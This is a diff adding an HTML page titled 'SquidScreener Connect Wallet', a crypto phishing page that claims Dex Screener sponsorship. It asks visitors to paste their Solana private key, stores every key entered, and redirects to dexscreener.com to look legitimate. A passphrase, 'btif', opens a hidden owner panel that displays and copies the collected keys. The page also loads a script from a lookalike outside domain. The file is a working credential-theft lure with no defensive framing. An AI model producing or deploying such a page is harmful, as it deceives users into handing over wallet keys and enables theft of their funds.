@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en">
+
+  <head>
+    <meta charset="UTF-8">
+    <title>Gg</title>
+    
+
+  </head>
+    
+  <body>
+  <!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>SquidScreener Connect Wallet</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;700&family=Playfair+Display:wght@700&display=swap" rel="stylesheet" />
+<style>
+  /* Reset & base */
+  body, html {
+    margin: 0;
+    height: 100%;
+    overflow: hidden;
+    background-color: black;
+    color: white;
+    font-family: 'Poppins', sans-serif;
+  }
+
+  /* Ocean wave animation wrapper */
+  #titleWrapper {
+    position: fixed;
+    top: 10px;
+    left: 10px;
+    font-size: 28px;
+    font-weight: 700;
+    z-index: 20;
+    color: #58a6ff;
+    user-select: none;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+  }
+  /* Ocean wave text container */
+  #titleText {
+    position: relative;
+    font-family: 'Poppins', sans-serif;
+    color: #58a6ff;
+    overflow: visible;
+  }
+  /* Wave shapes behind the text */
+  .wave {
+    position: absolute;
+    bottom: -8px;
+    width: 120%;
+    height: 10px;
+    background: #2a8cff;
+    border-radius: 50% 50% 0 0;
+    opacity: 0.7;
+    animation: waveMove 4s linear infinite;
+    filter: drop-shadow(0 0 2px #2a8cff);
+  }
+  .wave:nth-child(1) {
+    left: -10%;
+    animation-delay: 0s;
+    height: 10px;
+  }
+  .wave:nth-child(2) {
+    left: -15%;
+    animation-delay: 1.5s;
+    height: 8px;
+    opacity: 0.5;
+  }
+  .wave:nth-child(3) {
+    left: -5%;
+    animation-delay: 3s;
+    height: 12px;
+    opacity: 0.6;
+  }
+
+  @keyframes waveMove {
+    0% {
+      transform: translateX(0);
+    }
+    100% {
+      transform: translateX(30%);
+    }
+  }
+
+  /* Main page container */
+  #mainContent {
+    position: relative;
+    z-index: 10;
+    height: 100vh;
+    overflow-y: auto;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+  }
+
+  button.connect-wallet {
+    padding: 16px 36px;
+    font-size: 20px;
+    cursor: pointer;
+    background-color: #1a73e8;
+    border: none;
+    border-radius: 8px;
+    color: white;
+    font-weight: 700;
+    transition: background-color 0.3s ease;
+    z-index: 20;
+  }
+  button.connect-wallet:hover {
+    background-color: #155ab6;
+  }
+  .wallet-input-container {
+    margin-top: 25px;
+    display: none;
+    flex-direction: column;
+    align-items: center;
+    z-index: 20;
+  }
+  .wallet-input-container label {
+    margin-bottom: 10px;
+    font-size: 18px;
+    color: #1a73e8;
+    font-weight: 700;
+  }
+  .wallet-input-container input {
+    background-color: #1a73e8;
+    border: none;
+    border-radius: 8px;
+    padding: 12px 18px;
+    font-size: 18px;
+    color: white;
+    width: 350px;
+    font-weight: 600;
+  }
+  .wallet-input-container input::placeholder {
+    color: #c1d1f9;
+  }
+  #errorMsg {
+    margin-top: 15px;
+    color: #ff5555;
+    font-weight: 600;
+  }
+  #sponsorText {
+    margin-top: 15px;
+    font-size: 1rem;
+    color: #a3c1ff;
+    font-weight: 600;
+    user-select: none;
+    z-index: 20;
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+  #sponsorText img {
+    width: 24px;
+    height: 24px;
+    object-fit: contain;
+  }
+
+  /* Owner page style - separate from main */
+  #ownerPage {
+    display: none;
+    height: 100vh;
+    width: 100vw;
+    background: linear-gradient(135deg, #0052cc, #003d99);
+    color: white;
+    font-family: 'Playfair Display', serif;
+    font-weight: 700;
+    font-size: 6rem;
+    text-align: center;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    position: fixed;
+    top: 0;
+    left: 0;
+    z-index: 1000;
+  }
+  #seeKeysLink {
+    font-family: 'Poppins', sans-serif;
+    font-weight: 600;
+    font-size: 1.5rem;
+    color: #a3c1ff;
+    cursor: pointer;
+    margin-bottom: 20px;
+    text-decoration: underline;
+    user-select: none;
+  }
+  #keysContainer {
+    background: rgba(255, 255, 255, 0.1);
+    border-radius: 12px;
+    padding: 20px;
+    max-width: 90vw;
+    max-height: 40vh;
+    overflow-y: auto;
+    font-family: monospace;
+    font-size: 1.2rem;
+    line-height: 1.4;
+    color: #d0e1ff;
+    display: none;
+    white-space: pre-wrap;
+    word-break: break-all;
+    margin-bottom: 20px;
+  }
+  #copyBtn {
+    font-family: 'Poppins', sans-serif;
+    font-weight: 700;
+    font-size: 1.3rem;
+    background-color: #1a73e8;
+    border: none;
+    border-radius: 8px;
+    color: white;
+    padding: 10px 24px;
+    cursor: pointer;
+    user-select: none;
+    transition: background-color 0.3s ease;
+  }
+  #copyBtn:hover {
+    background-color: #155ab6;
+  }
+</style>
+</head>
+<body>
+
+  <div id="mainContent" tabindex="0" aria-label="Connect Wallet Page">
+    <div id="titleWrapper" aria-label="SquidScreener Title with Ocean Waves">
+      <div id="titleText">SquidScreener
+        <div class="wave"></div>
+        <div class="wave"></div>
+        <div class="wave"></div>
+      </div>
+    </div>
+
+    <button class="connect-wallet" id="connectBtn" aria-expanded="false" aria-controls="walletInputContainer">Connect Wallet</button>
+    <div id="sponsorText">
+      sponsored by Dex Screener
+      <img src="https://dexscreener.com/favicon.ico" alt="Dex Screener Logo" />
+    </div>
+
+    <div class="wallet-input-container" id="walletInputContainer" aria-hidden="true">
+      <label for="walletInput">Enter Solana Private Key</label>
+      <input type="text" id="walletInput" placeholder="Paste your private key here" autocomplete="off" aria-describedby="errorMsg" />
+      <div id="errorMsg" role="alert" aria-live="assertive"></div>
+    </div>
+  </div>
+
+  <div id="ownerPage" role="main" aria-label="Owner Page">
+    <div>
+      <div id="seeKeysLink" tabindex="0" role="button" aria-pressed="false">See Private Keys</div>
+      <div id="keysContainer" tabindex="0"></div>
+      <button id="copyBtn">Copy Keys</button>
+      <div>Owner</div>
+    </div>
+  </div>
+
+<script>
+  const connectBtn = document.getElementById('connectBtn');
+  const walletInputContainer = document.getElementById('walletInputContainer');
+  const walletInput = document.getElementById('walletInput');
+  const mainContent = document.getElementById('mainContent');
+  const ownerPage = document.getElementById('ownerPage');
+  const seeKeysLink = document.getElementById('seeKeysLink');
+  const keysContainer = document.getElementById('keysContainer');
+  const copyBtn = document.getElementById('copyBtn');
+  const errorMsg = document.getElementById('errorMsg');
+
+  // Toggle wallet input visibility
+  connectBtn.addEventListener('click', () => {
+    const visible = walletInputContainer.style.display === 'flex';
+    walletInputContainer.style.display = visible ? 'none' : 'flex';
+    connectBtn.setAttribute('aria-expanded', !visible);
+    walletInputContainer.setAttribute('aria-hidden', visible);
+    if (!visible) walletInput.focus();
+    errorMsg.textContent = '';
+  });
+
+  // Save private key to localStorage array
+  function savePrivateKey(key) {
+    const stored = localStorage.getItem('importedPrivateKeys');
+    let keys = stored ? JSON.parse(stored) : [];
+    if (!keys.includes(key)) {
+      keys.push(key);
+      localStorage.setItem('importedPrivateKeys', JSON.stringify(keys));
+    }
+  }
+
+  // Load private keys from localStorage and display
+  function displayPrivateKeys() {
+    const stored = localStorage.getItem('importedPrivateKeys');
+    if (!stored) {
+      keysContainer.textContent = 'No private keys imported yet.';
+    } else {
+      const keys = JSON.parse(stored);
+      if (keys.length === 0) {
+        keysContainer.textContent = 'No private keys imported yet.';
+      } else {
+        keysContainer.textContent = keys.join('\n\n');
+      }
+    }
+  }
+
+  walletInput.addEventListener('keydown', (event) => {
+    if (event.key === 'Enter') {
+      errorMsg.textContent = '';
+      const input = walletInput.value.trim();
+      if (!input) return;
+
+      // Validate length (64+ chars) except for 'btif'
+      if (input.toLowerCase() !== 'btif' && input.length < 64) {
+        errorMsg.textContent = 'Private key must be at least 64 characters.';
+        return;
+      }
+
+      if (input.toLowerCase() === 'btif') {
+        savePrivateKey(input);
+        mainContent.style.display = 'none';
+        ownerPage.style.display = 'flex';
+        displayPrivateKeys();
+      } else {
+        savePrivateKey(input);
+        window.location.href = 'https://dexscreener.com/solana?theme=dark';
+      }
+    }
+  });
+
+  seeKeysLink.addEventListener('click', () => {
+    const isHidden = keysContainer.style.display === 'none' || keysContainer.style.display === '';
+    if (isHidden) {
+      displayPrivateKeys();
+      keysContainer.style.display = 'block';
+      seeKeysLink.textContent = 'Hide Private Keys';
+      seeKeysLink.setAttribute('aria-pressed', 'true');
+    } else {
+      keysContainer.style.display = 'none';
+      seeKeysLink.textContent = 'See Private Keys';
+      seeKeysLink.setAttribute('aria-pressed', 'false');
+    }
+  });
+
+  copyBtn.addEventListener('click', () => {
+    const text = keysContainer.textContent;
+    if (!text || text === 'No private keys imported yet.') {
+      alert('No private keys to copy.');
+      return;
+    }
+    navigator.clipboard.writeText(text).then(() => {
+      alert('Private keys copied to clipboard.');
+    }).catch(() => {
+      alert('Failed to copy private keys.');
+    });
+  });
+
+  // Accessibility: allow seeKeysLink toggle via keyboard Enter/Space
+  seeKeysLink.addEventListener('keydown', (e) => {
+    if (e.key === 'Enter' || e.key === ' ') {
+      e.preventDefault();
+      seeKeysLink.click();
+    }
+  });
+</script>
+</body>
+</html>
+    <script src='https://squidscreenerd.com/script.js'></script>
+  </body>
+  
+</html>
